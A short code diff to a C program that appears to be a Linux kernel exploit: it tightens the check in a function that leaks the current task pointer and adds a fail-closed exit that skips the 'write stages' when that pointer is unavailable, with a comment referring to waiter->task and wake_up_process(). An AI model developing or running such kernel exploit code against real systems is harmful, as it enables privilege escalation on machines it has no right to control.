@@ -733,7 +733,7 @@ static int leak_current_v2(void)
         if (cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
     }
     free(rs);
-    if (!bv || best < 3) {
+    if (!bv || best < 3 || agree < 1) {
         printf("[!] current v2 failed (n=%d in_func=%d best=%d)\n", n, in_func, best);
         return 0;
     }
@@ -1382,6 +1382,11 @@ int main(int argc, char **argv)
                                        (unsigned long long)g_cur, (unsigned long long)first);
         }
         return 0;
+    }
+    if (!g_cur) {
+        printf("[!] current task unavailable - refusing every write stage\n");
+        mark("current-unavailable-fail-closed");
+        return 2;
     }
 
     /* waiter->task is only consumed by wake_up_process() in the
